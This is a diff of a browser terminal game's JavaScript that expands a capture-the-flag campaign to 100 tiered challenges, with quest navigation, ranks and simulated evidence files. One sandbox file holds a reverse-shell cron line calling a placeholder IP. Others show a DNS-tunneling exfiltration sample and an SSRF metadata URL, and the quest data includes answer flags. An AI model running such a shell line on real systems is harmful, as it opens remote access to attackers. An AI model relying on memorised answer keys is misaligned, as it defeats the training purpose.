@@ -1328,7 +1328,7 @@
       bottomDockGrid
     ]);
 
-    const LOCKED_QUICK_CMDS = ['quests', 'challenge', 'ls', 'tools', 'rank', 'ctf-hud', 'help'];
+    const LOCKED_QUICK_CMDS = ['quests', 'hop next', 'ls', 'tools', 'tracks', 'rank', 'ctf-hud', 'help'];
     const UNLOCKED_QUICK_CMDS = ['help', 'vdisplay', 'update', 'powershell', 'cmd', 'programs', 'files', 'ip', 'satellites', 'threats', 'settings', 'world', 'clear', 'logout'];
 
     const UNLOCKED_AUTOCOMPLETE = [
@@ -1734,7 +1734,7 @@
       });
     }
 
-    const VISITOR_QUICK_CMDS = ['quests', 'tools', 'rank', 'vdisplay', 'cctv', 'anon', 'browser', 'leak', 'world', 'nav', 'whoami', 'logout'];
+    const VISITOR_QUICK_CMDS = ['quests', 'hop next', 'tools', 'rank', 'vdisplay', 'cctv', 'anon', 'browser', 'leak', 'world', 'logout'];
 
     function renderQuickChips() {
       chipsWrap.textContent = '';
@@ -3871,86 +3871,60 @@
       } catch (_e) { /* silent */ }
     }
 
-    // ==================== 5-QUEST PROGRESSIVE CTF CAMPAIGN & SANDBOXED EVIDENCE FILESYSTEM ====================
-    const CTF_RANKS = [
-      'RANK 0 // UNVERIFIED OBSERVER',
-      'RANK 1 // CIPHER ANALYST',
-      'RANK 2 // NETWORK HUNTER',
-      'RANK 3 // SECTOR MIRAGE OPERATIVE',
-      'RANK 4 // PHANTOM ARCHITECT',
-      'RANK 5 // LABYRINTH MASTER'
-    ];
+    // ==================== 100-CHALLENGE REAL-WORLD CYBERSECURITY CTF CAMPAIGN & SANDBOX ====================
+    const CTF100_DATA = (global.FS_CTF_CURRICULUM_100 && Array.isArray(global.FS_CTF_CURRICULUM_100.quests) && global.FS_CTF_CURRICULUM_100.quests.length)
+      ? global.FS_CTF_CURRICULUM_100
+      : null;
 
-    const CTF_QUEST_CHAIN = [
+    const CTF_RANK_DEFS = CTF100_DATA ? CTF100_DATA.ranks : [
+      { rank: 0, title: 'RANK 0 // RECRUIT', minSolved: 0, minXp: 0, unlock: 'EASY Tier + 14 Sandboxed Tools' },
+      { rank: 1, title: 'RANK 1 // JUNIOR SOC ANALYST', minSolved: 1, minXp: 100, unlock: 'SOC Triage Badge' },
+      { rank: 2, title: 'RANK 2 // CIPHER & LOG INVESTIGATOR', minSolved: 3, minXp: 300, unlock: 'NORMAL Tier + auth_jwt.tok' },
+      { rank: 3, title: 'RANK 3 // SECTOR MIRAGE OPERATIVE', minSolved: 5, minXp: 600, unlock: 'SECTOR MIRAGE + apex_shard.enc' },
+      { rank: 4, title: 'RANK 4 // NETWORK & CLOUD DEFENDER', minSolved: 12, minXp: 1800, unlock: 'HARD Tier' },
+      { rank: 5, title: 'RANK 5 // INCIDENT RESPONDER (DFIR)', minSolved: 25, minXp: 4500, unlock: 'DFIR Mastery' },
+      { rank: 6, title: 'RANK 6 // THREAT HUNTER', minSolved: 40, minXp: 8000, unlock: 'ELITE Tier' },
+      { rank: 7, title: 'RANK 7 // RED/BLUE TEAM SPECIALIST', minSolved: 60, minXp: 13500, unlock: 'Specialist Seal' },
+      { rank: 8, title: 'RANK 8 // PRINCIPAL SECURITY ARCHITECT', minSolved: 80, minXp: 20000, unlock: 'Architect Seal' },
+      { rank: 9, title: 'RANK 9 // GRANDMASTER WHITE-HAT', minSolved: 100, minXp: 27250, unlock: '100/100 Conquered!' }
+    ];
+    const CTF_RANKS = CTF_RANK_DEFS.map((r) => r.title);
+    const CTF_TIER_META = (CTF100_DATA && CTF100_DATA.tiers) || {
+      easy: { label: 'EASY', xp: 100, reqRank: 0, range: '001-025' },
+      normal: { label: 'NORMAL', xp: 200, reqRank: 2, range: '026-055' },
+      hard: { label: 'HARD', xp: 350, reqRank: 4, range: '056-080' },
+      elite: { label: 'ELITE', xp: 500, reqRank: 6, range: '081-100' }
+    };
+
+    const CTF_QUEST_CHAIN = CTF100_DATA ? CTF100_DATA.quests : [
       {
-        id: 'OP-01',
-        rankNum: 1,
-        xp: 200,
-        title: 'Signal Intercept (Double-Layer Decoding)',
-        artifact: 'signal_01.hex',
-        objective: 'Inspect "signal_01.hex" using "cat signal_01.hex", unwrap Hex ("hex2txt") then Base64 ("b64dec"), and submit the captured flag with "flag <FS{...}>".',
-        hint: 'Run: cat signal_01.hex -> copy the hex into hex2txt <hex> -> pass the result into b64dec <b64>.',
+        num: 1, id: 'CTF-001', tier: 'easy', tierLabel: 'EASY', xp: 100, reqRank: 0, domain: 'SOC & Crypto',
+        title: 'Intercepted Base64 Auth Header',
+        prompt: 'Inspect "signal_01.hex" using "cat signal_01.hex", unwrap Hex ("hex2txt") then Base64 ("b64dec"), and submit "flag <answer>".',
+        hint: 'Run: cat signal_01.hex -> hex2txt <hex> -> b64dec <b64>.',
+        toolHint: 'b64dec',
+        lesson: 'Base64 is encoding, never encryption.',
         answers: ['fs{signal_breach}', 'signal_breach']
-      },
-      {
-        id: 'OP-02',
-        rankNum: 2,
-        xp: 250,
-        title: 'Proxy Breach & Subnet Boundary Triage',
-        artifact: 'waf_alert.log',
-        objective: 'Read "waf_alert.log" with "cat waf_alert.log". Compute the exact IPv4 broadcast address of the targeted CIDR block using "cidr <ip/prefix>" and submit "verify <ip>".',
-        hint: 'Look for the /26 CIDR inside waf_alert.log and run: cidr 192.168.40.64/26',
-        answers: ['192.168.40.127', 'fs{192.168.40.127}']
-      },
-      {
-        id: 'OP-03',
-        rankNum: 3,
-        xp: 300,
-        title: 'Shadow Persistence Audit (Unlocks Sector Mirage!)',
-        artifact: 'crontab.bak',
-        objective: 'Examine "crontab.bak" via "cat crontab.bak". Identify the 4-digit SUID octal mode matching "-rwsr-xr-x" (test with "chmod 4755") and submit "verify <octal>" to unlock Sector Mirage.',
-        hint: 'Use "chmod 4755" in TTY0 to verify which 4-digit mode produces -rwsr-xr-x.',
-        answers: ['4755', 'fs{4755}']
-      },
-      {
-        id: 'OP-04',
-        rankNum: 4,
-        xp: 350,
-        title: 'Phantom JWT & XOR Keystream Extraction',
-        artifact: 'auth_jwt.tok',
-        objective: 'Inspect "auth_jwt.tok" with "cat auth_jwt.tok", decode its token payload using "jwtdec <token>", then decrypt the embedded xor_shard with "xor <key> <hex>" and submit "verify <key>".',
-        hint: 'Decode auth_jwt.tok with jwtdec, read xor_key & xor_shard, then run: xor 0x3F <xor_shard>',
-        answers: ['mirage_key', 'fs{mirage_key}']
-      },
-      {
-        id: 'OP-05',
-        rankNum: 5,
-        xp: 400,
-        title: 'Labyrinth Apex (4-Stage Chained Cipher Mastery)',
-        artifact: 'apex_shard.enc',
-        objective: 'Inspect "apex_shard.enc" ("cat apex_shard.enc"). Chain 3 tools in sequence: "b64dec" -> "rev" -> "atbash" to recover the 8-letter Apex Master Key, then submit "flag <key>" for Rank 5.',
-        hint: 'Step 1: b64dec TElWQUNWS1o=  | Step 2: rev <out>  | Step 3: atbash <out>',
-        answers: ['apexzero', 'fs{apexzero}', 'fs{apex_zero}']
       }
     ];
+    const CTF_TOTAL_XP_POOL = (CTF100_DATA && CTF100_DATA.totalXp) || CTF_QUEST_CHAIN.reduce((a, q) => a + (q.xp || 100), 0);
 
     const CTF_SANDBOX_FILES = {
       'briefing.txt': [
-        '==============================================================',
-        '  FS-OS // LABYRINTH CTF CAMPAIGN BRIEFING (SANDBOX SECTOR 00)',
-        '==============================================================',
-        'Welcome, Challenger. Every artifact in this sandbox belongs to',
-        'the 5-Quest Cybersecurity Progression Arena:',
-        '  OP-01 [signal_01.hex]   -> Rank 1: Cipher Analyst (+200 XP)',
-        '  OP-02 [waf_alert.log]   -> Rank 2: Network Hunter (+250 XP)',
-        '  OP-03 [crontab.bak]     -> Rank 3: Unlocks SECTOR MIRAGE (+300 XP)',
-        '  OP-04 [auth_jwt.tok]    -> Rank 4: Phantom Architect (+350 XP)',
-        '  OP-05 [apex_shard.enc]  -> Rank 5: Labyrinth Master (+400 XP)',
-        'Type "tools" to list 14 built-in decoders/calculators, "quests"',
-        'to check your active mission, or "challenge" for 18 bonus drills.'
+        '==================================================================',
+        '  FS-OS // 100-CHALLENGE CYBERSECURITY CAREER CTF ARENA (TTY0)',
+        '==================================================================',
+        'Welcome, Challenger. Upskill across 100 realistic cyberspace tasks:',
+        '  EASY   [CTF-001..025] -> +100 XP each (Open at Rank 0)',
+        '  NORMAL [CTF-026..055] -> +200 XP each (Unlocks at Rank 2 / 3 solved)',
+        '  HARD   [CTF-056..080] -> +350 XP each (Unlocks at Rank 4 / 12 solved)',
+        '  ELITE  [CTF-081..100] -> +500 XP each (Unlocks at Rank 6 / 40 solved)',
+        '  SECTOR MIRAGE         -> Unlocks at Rank 3 (5 solved / 600+ XP)',
+        'Commands: "quests", "quests easy|normal|hard|elite", "hop <num>",',
+        '          "hop next", "tracks", "tools", "rank", "flag <answer>".'
       ],
       'signal_01.hex': [
-        '# [OP-01 INTERCEPTED TELEMETRY FRAME]',
+        '# [CTF-025 INTERCEPTED TELEMETRY FRAME]',
         '# Encoding Layers: HEX -> BASE64 -> FLAG',
         'PAYLOAD_HEX = 52 6c 4e 37 55 30 6c 48 54 6b 46 4d 58 30 4a 53 52 55 46 44 53 48 30 3d',
         '# Tip: hex2txt <hex>  then  b64dec <output>'
@@ -3958,91 +3932,259 @@
       'waf_alert.log': [
         '2027-01-02T04:11:09Z [IDS-EDGE] ALERT vector=SSRF target=http://169.254.169.254/latest/meta-data/',
         '2027-01-02T04:11:12Z [NET-SEG]  CONTAINED_SUBNET=192.168.40.64/26',
-        '2027-01-02T04:11:15Z [TASK]     OP-02 requires the exact broadcast IPv4 of CONTAINED_SUBNET.',
+        '2027-01-02T04:11:15Z [TASK]     CTF-026 requires the exact broadcast IPv4 of CONTAINED_SUBNET.',
         '# Tip: Run "cidr 192.168.40.64/26" right inside this terminal.'
       ],
       'crontab.bak': [
-        '# [OP-03 INCIDENT RESPONSE SNAPSHOT — SANDBOX]',
+        '# [CTF-056 INCIDENT RESPONSE SNAPSHOT — SANDBOX]',
         '-rwsr-xr-x 1 root shadow 48120 Jan 02 03:10 /opt/labyrinth/escalate_bin',
         'MAGIC_HEADER = 7F 45 4C 46 02 01 01 00',
         '*/5 * * * * shadow bash -i >& /dev/tcp/198.51.100.4/4444 0>&1',
         '# [TASK] Submit the 4-digit SUID chmod octal for "-rwsr-xr-x" (test with "chmod 4755").'
       ],
       'auth_jwt.tok': [
-        '# [OP-04 PHANTOM SESSION TOKEN — RANK 4 ELEVATION]',
-        'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJvcCI6Ik9QLTA0Iiwibm9kZSI6InNlY3Rvci1taXJhZ2UiLCJ4b3Jfa2V5IjoiMHgzRiIsInhvcl9zaGFyZCI6IjcyIDc2IDZkIDdlIDc4IDdhIDYwIDc0IDdhIDY2IiwiaGludCI6InhvciAweDNGIDx4b3Jfc2hhcmQ-In0.sig_sealed',
+        '# [CTF-070 PHANTOM SESSION TOKEN — RANK 2+ EVIDENCE]',
+        'eyJhbGciOiJIUzI1NiIsInR5cCI6IkpXVCJ9.eyJvcCI6IkNURi0wNzAiLCJub2RlIjoic2VjdG9yLW1pcmFnZSIsInhvcl9rZXkiOiIweDNGIiwieG9yX3NoYXJkIjoiNzIgNzYgNmQgN2UgNzggN2EgNjAgNzQgN2EgNjYiLCJoaW50IjoieG9yIDB4M0YgPHhvcl9zaGFyZD4ifQ.sig_sealed',
         '# Tip: Run "jwtdec <token>" then "xor 0x3F <xor_shard>".'
       ],
       'apex_shard.enc': [
-        '# [OP-05 LABYRINTH APEX FINAL SHARD — RANK 5 MASTERY]',
+        '# [CTF-081 LABYRINTH APEX FINAL SHARD — RANK 3+ EVIDENCE]',
         '# Cipher Chain: BASE64 -> REVERSE -> ATBASH',
         'SHARD = TElWQUNWS1o=',
         '# Tip: b64dec -> rev -> atbash -> submit with "flag <result>"'
       ],
       'dns_zone.txt': [
-        '; [PASSIVE DNS FORENSICS SAMPLE]',
+        '; [CTF-055 PASSIVE DNS FORENSICS SAMPLE — COVERT DNS TUNNELING]',
+        '657866696c3031396166.01.c2-sync.example.net. 60 IN TXT "high-entropy DNS tunneling exfiltration sample"',
         'mirage.example.net.  300 IN TXT "v=spf1 ip4:203.0.113.42 ~all"',
         '_dmarc.mirage.example.net. 300 IN TXT "v=DMARC1; p=reject; rua=mailto:sec@example.net"'
       ],
       'firewall.rules': [
-        '# [TOP-DOWN FIRST-MATCH RULE AUDIT SAMPLE]',
-        'RULE 01: ALLOW TCP DST 22 SRC ANY',
-        'RULE 02: DROP  TCP DST 22 SRC ANY  # Shadowed by Rule 01!'
+        '# [CTF-066 TOP-DOWN FIRST-MATCH RULE AUDIT SAMPLE]',
+        'RULE 01: ALLOW TCP DST 22 SRC 0.0.0.0/0',
+        'RULE 02: DENY  TCP DST 22 SRC 203.0.113.0/24  # Shadowed by Rule 01!'
       ]
     };
 
-    const CTF_STATE_KEY = 'fs_ctf_quest_state_v1';
+    const CTF_STATE_KEY = 'fs_ctf_100_state_v2';
+    function computeCtfRank(solvedCount, xp) {
+      let best = 0;
+      for (let i = 0; i < CTF_RANK_DEFS.length; i += 1) {
+        const r = CTF_RANK_DEFS[i];
+        if (solvedCount >= r.minSolved && xp >= r.minXp) best = r.rank;
+      }
+      return best;
+    }
+
     function loadCtfQuestState() {
       try {
-        const parsed = JSON.parse(global.sessionStorage.getItem(CTF_STATE_KEY) || '{}');
-        return {
-          solvedQuests: Array.isArray(parsed.solvedQuests) ? parsed.solvedQuests : [],
-          xp: Number(parsed.xp || 0) || 0,
-          rank: Math.max(0, Math.min(5, Number(parsed.rank || 0) || 0))
-        };
+        const raw = (global.localStorage && global.localStorage.getItem(CTF_STATE_KEY))
+          || (global.sessionStorage && global.sessionStorage.getItem(CTF_STATE_KEY))
+          || '{}';
+        const parsed = JSON.parse(raw);
+        const solvedQuests = Array.isArray(parsed.solvedQuests) ? parsed.solvedQuests : [];
+        const xp = Number(parsed.xp || 0) || 0;
+        const activeQuestNum = Math.max(1, Math.min(CTF_QUEST_CHAIN.length, Number(parsed.activeQuestNum || 1) || 1));
+        const rank = Math.max(
+          Math.min(9, Number(parsed.rank || 0) || 0),
+          computeCtfRank(solvedQuests.length, xp)
+        );
+        return { solvedQuests, xp, rank, activeQuestNum };
       } catch (_e) {
-        return { solvedQuests: [], xp: 0, rank: 0 };
+        return { solvedQuests: [], xp: 0, rank: 0, activeQuestNum: 1 };
       }
     }
     const ctfQuestState = loadCtfQuestState();
     function saveCtfQuestState() {
-      try { global.sessionStorage.setItem(CTF_STATE_KEY, JSON.stringify(ctfQuestState)); } catch (_e) { /* ignore */ }
-    }
-    function getActiveQuest() {
-      return CTF_QUEST_CHAIN.find((q) => !ctfQuestState.solvedQuests.includes(q.id)) || CTF_QUEST_CHAIN[CTF_QUEST_CHAIN.length - 1];
+      try {
+        const s = JSON.stringify(ctfQuestState);
+        if (global.localStorage) global.localStorage.setItem(CTF_STATE_KEY, s);
+        if (global.sessionStorage) global.sessionStorage.setItem(CTF_STATE_KEY, s);
+      } catch (_e) { /* ignore */ }
     }
 
-    function printQuestLadder() {
-      const active = getActiveQuest();
-      printLine('====================================================================', 'dim');
-      printLine(`[CTF CAMPAIGN] ${CTF_RANKS[ctfQuestState.rank] || CTF_RANKS[0]} • ${ctfQuestState.xp} XP (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} CLEARED)`, 'ok');
+    function isQuestUnlocked(q) {
+      if (!q) return false;
+      const req = Number(q.reqRank || 0);
+      return ctfQuestState.rank >= req;
+    }
+
+    function getTierSolvedCounts() {
+      const counts = { easy: 0, normal: 0, hard: 0, elite: 0 };
+      const solvedSet = new Set(ctfQuestState.solvedQuests);
       CTF_QUEST_CHAIN.forEach((q) => {
-        const done = ctfQuestState.solvedQuests.includes(q.id);
-        const isCur = !done && active && active.id === q.id;
-        const badge = done ? '[CLEARED]' : (isCur ? '[ACTIVE ]' : '[LOCKED ]');
-        printLine(`  ${badge} ${q.id} — ${q.title} (${q.artifact} • +${q.xp} XP)`, done ? 'ok' : (isCur ? 'access' : 'dim'));
+        if (solvedSet.has(q.id) && counts[q.tier] != null) counts[q.tier] += 1;
       });
-      if (active && !ctfQuestState.solvedQuests.includes(active.id)) {
-        printLine(`MISSION : ${active.objective}`, 'sys');
-        printLine('SUBMIT  : flag <answer>  or  verify <answer>  •  Toolkit: "tools"  •  Files: "ls"', 'dim');
-      } else {
-        printLine('[APEX COMPLETE] You achieved RANK 5 // LABYRINTH MASTER! Keep sharpening skills via "challenge next".', 'ok');
+      return counts;
+    }
+
+    function getActiveQuest() {
+      const byNum = CTF_QUEST_CHAIN.find((q) => q.num === ctfQuestState.activeQuestNum);
+      if (byNum && isQuestUnlocked(byNum)) return byNum;
+      const firstOpen = CTF_QUEST_CHAIN.find((q) => isQuestUnlocked(q) && !ctfQuestState.solvedQuests.includes(q.id));
+      return firstOpen || CTF_QUEST_CHAIN[0];
+    }
+
+    function findNextUnsolvedQuest(preferTier, afterNum = 0) {
+      const solvedSet = new Set(ctfQuestState.solvedQuests);
+      const pool = CTF_QUEST_CHAIN.filter((q) => isQuestUnlocked(q) && !solvedSet.has(q.id) && (!preferTier || q.tier === preferTier));
+      if (!pool.length) return null;
+      return pool.find((q) => q.num > afterNum) || pool[0];
+    }
+
+    function printSingleQuestBrief(q) {
+      if (!q) return;
+      const solved = ctfQuestState.solvedQuests.includes(q.id);
+      printLine('====================================================================', 'dim');
+      printLine(`[${q.id} // ${q.tierLabel} • ${q.domain} • +${q.xp} XP] ${q.title}${solved ? ' [✓ SOLVED]' : ''}`, solved ? 'ok' : 'access');
+      printLine(`TASK   : ${q.prompt}`, 'sys');
+      printLine(`SUBMIT : flag <answer>  •  Hint: "hint"  •  Hop: "hop <1-100>" or "hop next"`, 'dim');
+      printLine('====================================================================', 'dim');
+    }
+
+    function printQuestLadder(filterArg) {
+      const raw = String(filterArg || '').trim().toLowerCase();
+      const solvedSet = new Set(ctfQuestState.solvedQuests);
+      const tc = getTierSolvedCounts();
+      const active = getActiveQuest();
+
+      let tierFilter = '';
+      let pageNum = 1;
+      if (['easy', 'normal', 'hard', 'elite'].includes(raw)) {
+        tierFilter = raw;
+      } else if (/^\d+$/.test(raw)) {
+        pageNum = Math.max(1, Number(raw));
+      } else if (raw && raw !== 'all') {
+        const byDomain = CTF_QUEST_CHAIN.filter((q) => q.domain.toLowerCase().includes(raw) || q.title.toLowerCase().includes(raw));
+        if (byDomain.length) {
+          printLine(`=== MATCHING CTF QUESTS ("${raw}" • ${byDomain.length} found) ===`, 'ok');
+          byDomain.slice(0, 15).forEach((q) => {
+            const done = solvedSet.has(q.id);
+            const open = isQuestUnlocked(q);
+            const b = done ? '[✓]' : (!open ? `[🔒R${q.reqRank}]` : (active && active.id === q.id ? '[►]' : '[○]'));
+            printLine(`  ${b} #${String(q.num).padStart(3, '0')} [${q.tierLabel.padEnd(6)}] ${q.title} (+${q.xp}XP • ${q.domain})`, done ? 'ok' : (open ? 'sys' : 'dim'));
+          });
+          printLine('Jump to any unlocked quest: "hop <number>" (e.g. "hop 12")', 'dim');
+          return;
+        }
       }
+
+      const list = tierFilter ? CTF_QUEST_CHAIN.filter((q) => q.tier === tierFilter) : CTF_QUEST_CHAIN;
+      const perPage = 10;
+      const totalPages = Math.max(1, Math.ceil(list.length / perPage));
+      if (!raw && !tierFilter && active) {
+        pageNum = Math.min(totalPages, Math.floor((active.num - 1) / perPage) + 1);
+      } else {
+        pageNum = Math.min(totalPages, pageNum);
+      }
+      const slice = list.slice((pageNum - 1) * perPage, pageNum * perPage);
+
+      printLine('====================================================================', 'dim');
+      printLine(`[100-QUEST CTF ARENA] ${CTF_RANKS[ctfQuestState.rank]} • ${ctfQuestState.xp}/${CTF_TOTAL_XP_POOL} XP (${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length} SOLVED)`, 'ok');
+      printLine(`TIERS : EASY ${tc.easy}/25 (R0) | NORMAL ${tc.normal}/30 (R2) | HARD ${tc.hard}/25 (R4) | ELITE ${tc.elite}/20 (R6)`, 'sys');
+      printLine(`VIEW  : ${tierFilter ? tierFilter.toUpperCase() : 'ALL 100 QUESTS'} — Page ${pageNum}/${totalPages} (use "quests <1-${totalPages}>" or "quests easy|normal|hard|elite")`, 'dim');
+      slice.forEach((q) => {
+        const done = solvedSet.has(q.id);
+        const open = isQuestUnlocked(q);
+        const isCur = active && active.id === q.id;
+        const badge = done ? '[✓ SOLVED]' : (!open ? `[🔒 R${q.reqRank} ]` : (isCur ? '[► ACTIVE]' : '[○ OPEN  ]'));
+        printLine(`  ${badge} #${String(q.num).padStart(3, '0')} [${q.tierLabel.padEnd(6)}] ${q.title} (${q.domain} • +${q.xp}XP)`, done ? 'ok' : (isCur ? 'access' : (open ? 'sys' : 'dim')));
+      });
+      if (active) {
+        printLine(`ACTIVE #${String(active.num).padStart(3, '0')} -> ${active.prompt}`, 'access');
+      }
+      printLine('HOP ANYTIME: "hop <1-100>" | "hop next" | "hop easy|normal|hard|elite" | "tracks" | "flag <ans>"', 'dim');
       printLine('====================================================================', 'dim');
     }
 
     function tryRunCtfToolkitCommand(cmd, restArgs, cleaned) {
-      if (cmd === 'quests' || cmd === 'quest' || cmd === 'missions') {
+      if (cmd === 'quests' || cmd === 'missions') {
         playHudSfx('tty-exec');
         reportTerminalProbe(cleaned, 'CHALLENGE_VIEWED');
-        printQuestLadder();
+        printQuestLadder(restArgs);
+        return true;
+      }
+      if (cmd === 'quest' || cmd === 'hop' || cmd === 'start' || cmd === 'select' || cmd === 'next') {
+        playHudSfx('tty-exec');
+        const targetArg = cmd === 'next' ? 'next' : String(restArgs || '').trim().toLowerCase();
+        if (!targetArg) {
+          printSingleQuestBrief(getActiveQuest());
+          return true;
+        }
+        let targetQ = null;
+        if (targetArg === 'next' || targetArg === 'random') {
+          const cur = getActiveQuest();
+          targetQ = findNextUnsolvedQuest('', cur ? cur.num : 0);
+          if (!targetQ) {
+            printLine('[ALL UNLOCKED CLEARED] Every unlocked quest is solved! Check "rank" to see your next tier or celebrate 100/100!', 'ok');
+            return true;
+          }
+        } else if (['easy', 'normal', 'hard', 'elite'].includes(targetArg)) {
+          const tierReq = CTF_TIER_META[targetArg]?.reqRank || 0;
+          if (ctfQuestState.rank < tierReq) {
+            const reqDef = CTF_RANK_DEFS[tierReq];
+            playHudSfx('tty-deny');
+            printLine(`[TIER SEALED] ${targetArg.toUpperCase()} Tier unlocks at ${reqDef ? reqDef.title : `RANK ${tierReq}`} (${reqDef ? `${reqDef.minSolved} solved & ${reqDef.minXp} XP` : ''}). Current: ${ctfQuestState.solvedQuests.length} solved, ${ctfQuestState.xp} XP.`, 'warn');
+            return true;
+          }
+          targetQ = findNextUnsolvedQuest(targetArg, 0) || CTF_QUEST_CHAIN.find((q) => q.tier === targetArg);
+        } else {
+          const mNum = targetArg.match(/^(?:ctf-)?0*(\d{1,3})$/);
+          if (mNum) {
+            const n = Number(mNum[1]);
+            targetQ = CTF_QUEST_CHAIN.find((q) => q.num === n) || null;
+          }
+        }
+        if (!targetQ) {
+          playHudSfx('tty-deny');
+          printLine('[USAGE] hop <1-100> | hop CTF-026 | hop next | hop easy|normal|hard|elite', 'warn');
+          return true;
+        }
+        if (!isQuestUnlocked(targetQ)) {
+          const reqDef = CTF_RANK_DEFS[targetQ.reqRank];
+          playHudSfx('tty-deny');
+          printLine(`[QUEST SEALED // ${targetQ.id}] ${targetQ.tierLabel} Tier requires ${reqDef ? reqDef.title : `RANK ${targetQ.reqRank}`} (${reqDef ? `${reqDef.minSolved} solved & ${reqDef.minXp} XP` : ''}). Solve more unlocked quests first ("hop next")!`, 'warn');
+          return true;
+        }
+        ctfQuestState.activeQuestNum = targetQ.num;
+        saveCtfQuestState();
+        reportTerminalProbe(cleaned, 'CHALLENGE_VIEWED');
+        printSingleQuestBrief(targetQ);
+        if (typeof refreshCtfQuestHudPanel === 'function') refreshCtfQuestHudPanel();
+        return true;
+      }
+      if (cmd === 'tracks' || cmd === 'domains') {
+        playHudSfx('tty-exec');
+        const solvedSet = new Set(ctfQuestState.solvedQuests);
+        const byDom = new Map();
+        CTF_QUEST_CHAIN.forEach((q) => {
+          const entry = byDom.get(q.domain) || { total: 0, done: 0 };
+          entry.total += 1;
+          if (solvedSet.has(q.id)) entry.done += 1;
+          byDom.set(q.domain, entry);
+        });
+        printLine('CYBERSECURITY CAREER TRACKS (100 REAL-WORLD CHALLENGES):', 'ok');
+        byDom.forEach((v, dom) => {
+          printLine(`  ${dom.padEnd(22)} ${String(v.done).padStart(2)}/${String(v.total).padEnd(2)} solved   (filter: quests ${dom.split(' ')[0].toLowerCase()})`, v.done === v.total ? 'ok' : 'sys');
+        });
         return true;
       }
       if (cmd === 'rank' || cmd === 'score' || cmd === 'progress') {
         playHudSfx('tty-exec');
-        printLine(`CLEARANCE : ${CTF_RANKS[ctfQuestState.rank] || CTF_RANKS[0]}`, 'ok');
-        printLine(`SCORE XP  : ${ctfQuestState.xp} / 1500 XP  •  Quests Cleared: ${ctfQuestState.solvedQuests.length}/5`, 'sys');
-        printLine(`SEALS     : ${ctfQuestState.rank >= 3 ? 'SECTOR MIRAGE UNLOCKED' : `Solve OP-01..OP-03 (${3 - Math.min(3, ctfQuestState.rank)} remaining) to unlock Sector Mirage`}`, ctfQuestState.rank >= 3 ? 'ok' : 'warn');
+        const tc = getTierSolvedCounts();
+        const curDef = CTF_RANK_DEFS[ctfQuestState.rank] || CTF_RANK_DEFS[0];
+        const nextDef = CTF_RANK_DEFS[ctfQuestState.rank + 1] || null;
+        printLine(`CLEARANCE : ${curDef.title}`, 'ok');
+        printLine(`SCORE XP  : ${ctfQuestState.xp} / ${CTF_TOTAL_XP_POOL} XP  •  Solved: ${ctfQuestState.solvedQuests.length}/${CTF_QUEST_CHAIN.length}`, 'sys');
+        printLine(`TIERS     : EASY ${tc.easy}/25 • NORMAL ${tc.normal}/30 • HARD ${tc.hard}/25 • ELITE ${tc.elite}/20`, 'sys');
+        printLine(`UNLOCKED  : ${curDef.unlock}`, 'ok');
+        if (nextDef) {
+          const needQ = Math.max(0, nextDef.minSolved - ctfQuestState.solvedQuests.length);
+          const needXp = Math.max(0, nextDef.minXp - ctfQuestState.xp);
+          printLine(`NEXT RANK : ${nextDef.title} — needs ${needQ} more solves & ${needXp} more XP -> Unlocks: ${nextDef.unlock}`, 'warn');
+        } else {
+          printLine('★ GRANDMASTER ACHIEVED — All 100 Real-World Cybersecurity Challenges Conquered! ★', 'ok');
+        }
         return true;
       }
       if (cmd === 'tools' || cmd === 'toolkit') {
@@ -4345,10 +4487,10 @@
       bootPlayed = true;
       playHudSfx('tty-boot');
       streamLines([
-        ['FuturisticSoftwares :: FS-OS // TERMINALDECK LABYRINTH REV 3.6', 'ok'],
-        ['Operator: Team White Hat // 5-Quest CTF Campaign & 14-Tool Sandbox', 'sys'],
-        ['> Access Sealed — Ready to elevate from Rank 0 to Rank 5 Labyrinth Master?', 'access'],
-        ['Type "quests" to start the 5-Quest CTF Campaign, "ls" & "tools" for 14 decoders, or "challenge" for 18 random drills.', 'dim']
+        ['FuturisticSoftwares :: FS-OS // TERMINALDECK 100-QUEST CTF ARENA REV 4.0', 'ok'],
+        ['Operator: Team White Hat // 100 Real-World Challenges • 4 Tiers • 14 CLI Tools', 'sys'],
+        ['> Access Sealed — Ready to climb from Rank 0 Recruit to Rank 9 Grandmaster (27,250 XP)?', 'access'],
+        ['Type "quests" to browse all 100 challenges, "hop <1-100>" to jump tasks, "tools" for 14 decoders, or "tracks".', 'dim']
       ], 95);
     }
 
@@ -4506,19 +4648,27 @@
 
       if (!terminalUnlocked && cmd === 'hint') {
         playHudSfx('tty-exec');
+        const activeQuest = getActiveQuest();
         const ch = getActiveCtfChallenge();
         reportTerminalProbe(cleaned, 'CHALLENGE_HINT');
+        if (activeQuest && !ctfQuestState.solvedQuests.includes(activeQuest.id)) {
+          printLine(`[QUEST HINT // ${activeQuest.id} (${activeQuest.tierLabel})] ${activeQuest.hint}`, 'sys');
+          if (activeQuest.toolHint && activeQuest.toolHint !== 'status') {
+            printLine(`[SUGGESTED CLI TOOL] Try built-in "${activeQuest.toolHint}" (run "tools" for syntax) • Submit via "flag <answer>"`, 'dim');
+          }
+          return;
+        }
         if (hintUsedThisLayer) {
-          printLine(`[HINT LIMIT // ${ch.id}] Cryptic nudge already issued for Layer ${ctfStageIdx + 1}/3. Rely on your own analytical skills — or "challenge next".`, 'warn');
+          printLine(`[HINT LIMIT // ${ch.id}] Nudge already issued for Layer ${ctfStageIdx + 1}/3 — try "challenge next" or "hop next".`, 'warn');
         } else {
           hintUsedThisLayer = true;
-          printLine(`[CRYPTIC NUDGE // LAYER ${ctfStageIdx + 1}/3 :: ${ch.id}] ${ch.hint}`, 'sys');
-          printLine('Submit your solution using: verify <answer> (0 hints remaining on this layer)', 'dim');
+          printLine(`[DRILL HINT // LAYER ${ctfStageIdx + 1}/3 :: ${ch.id}] ${ch.hint}`, 'sys');
+          printLine('Submit your solution using: verify <answer>', 'dim');
         }
         return;
       }
 
-      // Built-in Sandboxed CTF Toolkit & 5-Quest Progression Commands (Works in BOTH Locked & Sector Mirage modes!)
+      // Built-in Sandboxed CTF Toolkit & 100-Quest Progression Commands (Works in BOTH Locked & Sector Mirage modes!)
       if (!terminalUnlocked && tryRunCtfToolkitCommand(cmd, restArgs, cleaned)) {
         return;
       }
@@ -4529,46 +4679,64 @@
         const attempt = restArgs.toLowerCase().replace(/\s+/g, ' ').trim();
         if (!attempt) {
           playHudSfx('tty-deny');
